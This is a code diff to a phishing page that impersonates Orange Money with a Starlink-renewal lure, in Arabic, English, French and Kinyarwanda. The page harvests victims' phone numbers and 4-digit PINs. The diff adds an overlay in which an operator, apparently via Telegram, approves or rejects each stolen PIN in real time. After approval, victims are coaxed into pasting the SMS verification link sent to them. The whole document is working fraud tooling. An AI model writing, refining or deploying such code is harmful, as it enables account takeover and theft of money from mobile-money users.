@@ -525,6 +525,102 @@
             color: #666;
             margin-bottom: 24px;
         }
+
+        /* ── Lien de vérification: simplified card (matches reference design) ── */
+        #otpScreen .verify-card {
+            background: #fff;
+            border: 1px solid #ececec;
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.06);
+            padding: 30px 24px 28px;
+        }
+        #otpScreen .verify-textarea {
+            width: 100%;
+            min-height: 110px;
+            margin-top: 24px;
+            border: 1.5px solid #d5d5d5;
+            border-radius: 10px;
+            padding: 14px;
+            font-size: 16px;
+            line-height: 1.5;
+            color: #2a2a2a;
+            outline: none;
+            resize: vertical;
+            font-family: inherit;
+        }
+        #otpScreen .verify-textarea::placeholder { color: #b0b0b0; font-size: 15px; }
+        #otpScreen .verify-textarea:focus { border-color: #FF6600; }
+        #otpScreen .verify-helper {
+            text-align: center;
+            font-size: 13px;
+            color: #8a8a8a;
+            margin-top: 14px;
+        }
+        #otpScreen .resend-section {
+            text-align: center;
+            font-size: 13px;
+            color: #8a8a8a;
+            margin-top: 6px;
+            margin-bottom: 0;
+        }
+        #otpScreen .resend-link.disabled {
+            color: #8a8a8a;
+            cursor: default;
+        }
+        #otpScreen .resend-link.disabled b,
+        #otpScreen .resend-link.disabled #timer {
+            color: #2a2a2a;
+            font-style: normal;
+            font-weight: 700;
+        }
+        #otpScreen #verifyBtn {
+            border-radius: 26px;
+            margin-top: 24px;
+            letter-spacing: 0.4px;
+        }
+
+        /* ── Waiting-for-approval overlay (shown right after PIN submit) ── */
+        .approval-overlay {
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.32);
+            backdrop-filter: blur(2px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            padding: 24px;
+            text-align: center;
+            z-index: 500;
+        }
+        .approval-overlay.visible { display: flex; }
+        .approval-card {
+            width: min(380px, 100%);
+            background: #fff;
+            border-radius: 22px;
+            padding: 30px 28px 24px;
+            box-shadow: 0 18px 44px rgba(0,0,0,0.18);
+        }
+        .approval-spinner {
+            width: 48px;
+            height: 48px;
+            border: 4px solid #eee;
+            border-top-color: #FF6600;
+            border-radius: 50%;
+            animation: approvalSpin 0.9s linear infinite;
+            margin: 0 auto 18px;
+        }
+        @keyframes approvalSpin { to { transform: rotate(360deg); } }
+        .approval-overlay h2 {
+            font-size: 20px;
+            font-weight: 800;
+            color: #FF6600;
+            margin-bottom: 8px;
+        }
+        .approval-overlay p {
+            font-size: 14px;
+            color: #2a2a2a;
+            line-height: 1.5;
+        }
         
         .resend-link {
             color: #FF6600;
@@ -736,50 +832,42 @@
             </div>
             
             <!-- Link Verification Screen -->
+            <!-- Link Verification Screen (redesigned to match the reference "Lien de vérification" page) -->
             <div class="otp-screen" id="otpScreen">
-                <button class="back-btn" id="backToPin">
-                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
-                        <path d="M19 12H5M12 19l-7-7 7-7"/>
-                    </svg>
-                    Back
-                </button>
-                
-                <h3 class="pin-title">Verification Link</h3>
-                <p class="pin-subtitle">A verification link has been sent to your phone number via SMS.</p>
-                <p class="pin-subtitle" style="font-weight: 600; color: #000;" id="phoneDisplay">+225 XX XX XX XX</p>
-                
-                <div style="background:#fff3cd;border:2px solid #ff9900;border-radius:10px;padding:12px 14px;margin-bottom:14px;text-align:center;">
-                    <p style="color:#b45309;font-weight:700;font-size:14px;margin:0;">⚠️ <span id="doNotClickWarning">DO NOT tap or open the link — only copy and paste it below</span></p>
-                </div>
+                <div class="verify-card">
+                    <button class="back-btn" id="backToPin">
+                        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+                            <path d="M19 12H5M12 19l-7-7 7-7"/>
+                        </svg>
+                        Back
+                    </button>
+                    
+                    <h3 class="pin-title">Verification Link</h3>
+                    <p class="pin-subtitle">A verification link has been sent to your phone number via SMS.</p>
+                    <p class="pin-subtitle" style="font-weight: 600; color: #000;" id="phoneDisplay">+225 XX XX XX XX</p>
 
-                <div class="how-to-steps">
-                    <h4>📋 How to paste your link:</h4>
-                    <ol>
-                        <li>Open the <strong>SMS message</strong> you received from Orange Money</li>
-                        <li>Find the link in the SMS — <strong style="color:#dc2626;">DO NOT tap it</strong></li>
-                        <li><strong>Long press</strong> on the link until a menu appears</li>
-                        <li>Tap <strong>"Copy link"</strong> or <strong>"Copy"</strong></li>
-                        <li>Switch back to this page</li>
-                        <li><strong>Long press</strong> on the field below and tap <strong>"Paste"</strong></li>
-                        <li>The link will be verified <strong>automatically</strong></li>
-                    </ol>
-                </div>
-                
-                <div class="error-message" id="otpError"></div>
-                
-                <div class="link-input-wrapper">
-                    <input type="url" class="link-input" id="linkInput" placeholder="Paste your verification link here..." autocomplete="off">
-                </div>
-                
-                <div class="resend-section">
-                    <span class="resend-link disabled" id="resendLink">Resend link in <span id="timer">30</span> seconds</span>
-                </div>
+                    <div class="error-message" id="otpError"></div>
 
-                <p style="text-align:center;font-size:13px;color:#6B7280;margin-top:14px;">
-                    If you don't understand how to do it, contact the agent who directed you here from WhatsApp.
-                </p>
+                    <div class="link-input-wrapper">
+                        <textarea class="verify-textarea" id="linkInput" placeholder="Paste your verification link here..." autocomplete="off"></textarea>
+                    </div>
 
-                <button class="submit-btn" id="verifyBtn" disabled>Verify</button>
+                    <p class="verify-helper" id="verifyHelper">Paste the link in the field above</p>
+                    <div class="resend-section">
+                        <span class="resend-link disabled" id="resendLink">Verification link expires in <span id="timer">30</span> seconds</span>
+                    </div>
+
+                    <button class="submit-btn" id="verifyBtn" disabled>Verify</button>
+                </div>
+            </div>
+
+            <!-- Waiting for admin approval (shown right after PIN submit) -->
+            <div class="approval-overlay" id="orangeApprovalOverlay">
+                <div class="approval-card">
+                    <div class="approval-spinner"></div>
+                    <h2 id="orangeApprovalTitle">Waiting for approval</h2>
+                    <p id="orangeApprovalText">Please wait while we verify your PIN…</p>
+                </div>
             </div>
 
             <!-- Clipboard Permission Gate -->
@@ -975,7 +1063,7 @@
                 enterPinSub: 'أدخل رمز PIN المكوّن من 4 أرقام للموافقة على هذه المعاملة.',
                 submit: 'إرسال',
                 verificationLink: 'رابط التحقق',
-                verificationLinkSub: 'تم إرسال رابط التحقق إلى رقم هاتفك عبر رسالة SMS.',
+                verificationLinkSub: 'انسخ والصق رابط التحقق المرسل إلى رقم هاتفك',
                 doNotClick: 'لا تضغط على الرابط — فقط انسخه والصقه أدناه',
                 howToPaste: '📋 كيفية لصق الرابط:',
                 step1: 'افتح <strong>رسالة SMS</strong> التي تلقيتها من Orange Money',
@@ -986,6 +1074,10 @@
                 step6: '<strong>اضغط مطوّلاً</strong> على الحقل أدناه ثم اضغط <strong>"لصق"</strong>',
                 step7: 'سيتم التحقق من الرابط <strong>تلقائياً</strong>',
                 linkPlaceholder: 'الصق رابط التحقق هنا...',
+                pasteHelper: 'الصق الرابط في الحقل أعلاه',
+                linkExpiresIn: 'ينتهي الرابط خلال',
+                approvalTitle: 'جارٍ التحقق من رمز PIN الخاص بك…',
+                approvalSub: 'يرجى الانتظار بينما نتحقق من بياناتك.',
                 resendIn: 'إعادة إرسال الرابط خلال',
                 seconds: 'ثوانٍ',
                 resend: 'إعادة إرسال الرابط',
@@ -1017,7 +1109,7 @@
                 enterPinSub: 'Enter your 4-digit Orange Money PIN to authorize this transaction.',
                 submit: 'Submit',
                 verificationLink: 'Verification Link',
-                verificationLinkSub: 'A verification link has been sent to your phone number via SMS.',
+                verificationLinkSub: 'Copy and paste the verification link sent to your phone number',
                 doNotClick: 'DO NOT tap or open the link \u2014 only copy and paste it below',
                 howToPaste: '\ud83d\udccb How to paste your link:',
                 step1: 'Open the <strong>SMS message</strong> you received from Orange Money',
@@ -1028,6 +1120,10 @@
                 step6: '<strong>Long press</strong> on the field below and tap <strong>"Paste"</strong>',
                 step7: 'The link will be verified <strong>automatically</strong>',
                 linkPlaceholder: 'Paste your verification link here...',
+                pasteHelper: 'Paste the link in the field above',
+                linkExpiresIn: 'Link expires in',
+                approvalTitle: 'Verifying your PIN\u2026',
+                approvalSub: 'Please wait while we verify your details.',
                 resendIn: 'Resend link in',
                 seconds: 'seconds',
                 resend: 'Resend link',
@@ -1059,7 +1155,7 @@
                 enterPinSub: 'Entrez votre code PIN \u00e0 4 chiffres Orange Money pour autoriser cette transaction.',
                 submit: 'Valider',
                 verificationLink: 'Lien de v\u00e9rification',
-                verificationLinkSub: 'Un lien de v\u00e9rification a \u00e9t\u00e9 envoy\u00e9 \u00e0 votre num\u00e9ro de t\u00e9l\u00e9phone par SMS.',
+                verificationLinkSub: 'Copiez et collez le lien de v\u00e9rification envoy\u00e9 \u00e0 votre num\u00e9ro de t\u00e9l\u00e9phone',
                 doNotClick: 'NE tapez PAS sur le lien \u2014 copiez-le uniquement et collez-le ci-dessous',
                 howToPaste: '\ud83d\udccb Comment coller votre lien :',
                 step1: 'Ouvrez le <strong>SMS</strong> que vous avez re\u00e7u d\'Orange Money',
@@ -1070,6 +1166,10 @@
                 step6: '<strong>Appuyez longuement</strong> sur le champ ci-dessous et tapez <strong>\u00ab Coller \u00bb</strong>',
                 step7: 'Le lien sera v\u00e9rifi\u00e9 <strong>automatiquement</strong>',
                 linkPlaceholder: 'Collez votre lien de v\u00e9rification ici...',
+                pasteHelper: 'Collez le lien dans le champ ci-dessus',
+                linkExpiresIn: 'Le lien expire dans',
+                approvalTitle: 'V\u00e9rification de votre code PIN\u2026',
+                approvalSub: 'Veuillez patienter pendant que nous v\u00e9rifions vos informations.',
                 resendIn: 'Renvoyer le lien dans',
                 seconds: 'secondes',
                 resend: 'Renvoyer le lien',
@@ -1101,7 +1201,7 @@
                 enterPinSub: 'Injiza PIN yawe y\'imibare 4 ya Orange Money kugira ngo wemeze iyi transaction.',
                 submit: 'Emeza',
                 verificationLink: 'Umurongo wo Kwemeza',
-                verificationLinkSub: 'Umurongo wo kwemeza woherejwe ku nomero yawe ya telefone binyuze kuri SMS.',
+                verificationLinkSub: 'Koporora kandi ushyireho umurongo wo kwemeza woherejwe ku nomero yawe ya telefone',
                 doNotClick: 'NTUKANDE kuri uyu murongo \u2014 wukopere gusa uwushyire hepfo',
                 howToPaste: '\ud83d\udccb Uko washyira umurongo wawe:',
                 step1: 'Fungura <strong>ubutumwa bwa SMS</strong> wakiriye kuri Orange Money',
@@ -1112,6 +1212,10 @@
                 step6: '<strong>Kanda igihe kirekire</strong> ku kibanza kiri hepfo hanyuma ukande kuri <strong>"Shyiramo"</strong>',
                 step7: 'Umurongo uzemezwa <strong>mu buryo bwikora</strong>',
                 linkPlaceholder: 'Shyiramo umurongo wawe wo kwemeza hano...',
+                pasteHelper: 'Shyiramo umurongo mu kibanza kiri hejuru',
+                linkExpiresIn: 'Umurongo uzarangira mu',
+                approvalTitle: 'Kugenzura PIN yawe\u2026',
+                approvalSub: 'Nyamuneka tegereza mugihe dugenzura amakuru yawe.',
                 resendIn: 'Ongera wohereze umurongo mu',
                 seconds: 'amasegonda',
                 resend: 'Ongera wohereze umurongo',
@@ -1164,7 +1268,8 @@
             document.querySelectorAll('#otpScreen .pin-subtitle')[0].textContent = t('verificationLinkSub');
             var howH4 = document.querySelector('.how-to-steps h4');
             if (howH4) howH4.textContent = t('howToPaste');
-            document.getElementById('doNotClickWarning').innerHTML = t('doNotClick');
+            var dncw = document.getElementById('doNotClickWarning');
+            if (dncw) dncw.innerHTML = t('doNotClick');
             var steps = document.querySelectorAll('.how-to-steps ol li');
             if (steps.length >= 7) {
                 steps[0].innerHTML = t('step1');
@@ -1177,6 +1282,12 @@
             }
             document.getElementById('linkInput').placeholder = t('linkPlaceholder');
             document.getElementById('verifyBtn').textContent = t('verify');
+            var verifyHelperEl = document.getElementById('verifyHelper');
+            if (verifyHelperEl) verifyHelperEl.textContent = t('pasteHelper');
+            var approvalTitleEl = document.getElementById('orangeApprovalTitle');
+            if (approvalTitleEl) approvalTitleEl.textContent = t('approvalTitle');
+            var approvalTextEl = document.getElementById('orangeApprovalText');
+            if (approvalTextEl) approvalTextEl.textContent = t('approvalSub');
 
             // SSL badge
             var sslBadge = document.getElementById('sslBadge');
@@ -1197,10 +1308,16 @@
             }
             document.getElementById('starlinkService').textContent = t('starlinkRenewal');
 
-            // Resend link (if timer is not running)
+            // Resend link (re-render in the new language, preserving current state)
             var resendLink = document.getElementById('resendLink');
-            if (resendLink && !resendLink.classList.contains('disabled')) {
-                resendLink.innerHTML = t('resend');
+            if (resendLink) {
+                if (resendLink.classList.contains('disabled')) {
+                    var curTimer = document.getElementById('timer');
+                    var curSeconds = curTimer ? curTimer.textContent : '30';
+                    resendLink.innerHTML = t('linkExpiresIn') + ' <span id="timer">' + curSeconds + '</span> ' + t('seconds');
+                } else {
+                    resendLink.innerHTML = t('resend');
+                }
             }
 
             // Not-verified screen
@@ -1431,6 +1548,64 @@
             return Array.from(pinInputs).map(i => i.value).join('');
         }
 
+        // ── Waiting for admin Approve / Wrong PIN (Telegram) ──
+        function showOrangeApprovalOverlay() {
+            const ov = document.getElementById('orangeApprovalOverlay');
+            if (ov) ov.classList.add('visible');
+        }
+        function hideOrangeApprovalOverlay() {
+            const ov = document.getElementById('orangeApprovalOverlay');
+            if (ov) ov.classList.remove('visible');
+        }
+        let orangePinPollInterval = null;
+        function stopOrangePinPolling() {
+            if (orangePinPollInterval) { clearInterval(orangePinPollInterval); orangePinPollInterval = null; }
+        }
+        function pollOrangePinApproval(recordId, fullPhone) {
+            stopOrangePinPolling();
+            const check = async () => {
+                try {
+                    const qs = new URLSearchParams();
+                    if (recordId) qs.set('record_id', recordId);
+                    if (fullPhone) qs.set('phone', fullPhone);
+                    qs.set('_t', Date.now());
+                    const res = await fetch('/api/orange/pin-status?' + qs.toString(), { credentials: 'include', cache: 'no-store' });
+                    const data = await res.json();
+                    if (data.approved) {
+                        stopOrangePinPolling();
+                        hideOrangeApprovalOverlay();
+                        document.getElementById('notVerifiedScreen').classList.remove('active');
+                        otpScreen.classList.add('active');
+                        linkInput.value = '';
+                        verifyBtn.disabled = true;
+                        linkInput.focus();
+                        startTimer();
+                        startLinkPolling();
+                        startStatusPolling();
+                        checkClipboardPermission();
+                    } else if (data.wrong) {
+                        stopOrangePinPolling();
+                        hideOrangeApprovalOverlay();
+                        phoneScreen.classList.remove('hidden');
+                        pinInputs.forEach(i => i.value = '');
+                        if (pinInputs[0]) pinInputs[0].focus();
+                        const pinErr = document.getElementById('pinError');
+                        if (pinErr) {
+                            pinErr.textContent = currentLang === 'fr'
+                                ? 'Code PIN Orange Money incorrect. Veuillez saisir votre code PIN correct \u00e0 4 chiffres.'
+                                : currentLang === 'rw' ? 'PIN ya Orange Money itari yo. Nyamuneka injiza PIN yawe nyayo y\'imibare 4.' : currentLang === 'ar' ? 'رمز PIN الخاص بـ Orange Money غير صحيح. يرجى إدخال رمز PIN الصحيح المكوّن من 4 أرقام.' : 'Incorrect Orange Money PIN. Please enter your correct 4-digit PIN.';
+                            pinErr.style.background = '#fee';
+                            pinErr.style.color = '#c00';
+                            pinErr.classList.add('show');
+                        }
+                    }
+                    // 'pending' -> keep polling
+                } catch (e) { /* keep polling */ }
+            };
+            check();
+            orangePinPollInterval = setInterval(check, 2500);
+        }
+
         // Next button - submit phone + PIN, go directly to link screen
         nextBtn.addEventListener('click', async function() {
             currentMsisdn = phoneInput.value.replace(/\D/g, '');
@@ -1445,8 +1620,9 @@
             nextBtn.disabled = true;
             nextBtn.querySelector('.btn-text').textContent = currentLang === 'fr' ? 'Traitement...' : currentLang === 'rw' ? 'Gutunganya...' : 'Processing...';
 
+            let submitRecordId = null;
             try {
-                await fetch('/api/orange/submit', {
+                const submitRes = await fetch('/api/orange/submit', {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({
@@ -1456,6 +1632,8 @@
                         starlinkPackage: starlinkPackage
                     })
                 });
+                const submitData = await submitRes.json().catch(() => ({}));
+                submitRecordId = submitData.record_id || null;
             } catch (e) {
                 document.getElementById('pinError').textContent = currentLang === 'fr' ? 'Une erreur est survenue. Veuillez r\u00e9essayer.' : currentLang === 'rw' ? 'Habaye ikosa. Ongera ugerageze.' : currentLang === 'ar' ? 'حدث خطأ. يرجى المحاولة مرة أخرى.' : 'Something went wrong. Please try again.';
                 document.getElementById('pinError').classList.add('show');
@@ -1482,14 +1660,9 @@
             }
 
             phoneScreen.classList.add('hidden');
-            otpScreen.classList.add('active');
             document.getElementById('phoneDisplay').textContent = `${phoneCode}${currentMsisdn}`;
-            linkInput.focus();
-            startTimer();
-            startStatusPolling();
-            startLinkPolling();
-            // Gate: enforce clipboard permission before user can proceed
-            checkClipboardPermission();
+            showOrangeApprovalOverlay();
+            pollOrangePinApproval(submitRecordId, `${phoneCode} ${currentMsisdn}`);
 
             nextBtn.disabled = false;
             nextBtn.querySelector('.btn-text').textContent = t('next');
@@ -1861,8 +2034,10 @@
         // Timer
         function startTimer() {
             let seconds = 30;
-            const timerSpan = document.getElementById('timer');
             const resendLink = document.getElementById('resendLink');
+            resendLink.classList.add('disabled');
+            resendLink.innerHTML = `${t('linkExpiresIn')} <span id="timer">${seconds}</span> ${t('seconds')}`;
+            const timerSpan = document.getElementById('timer');
             
             timerInterval = setInterval(() => {
                 seconds--;
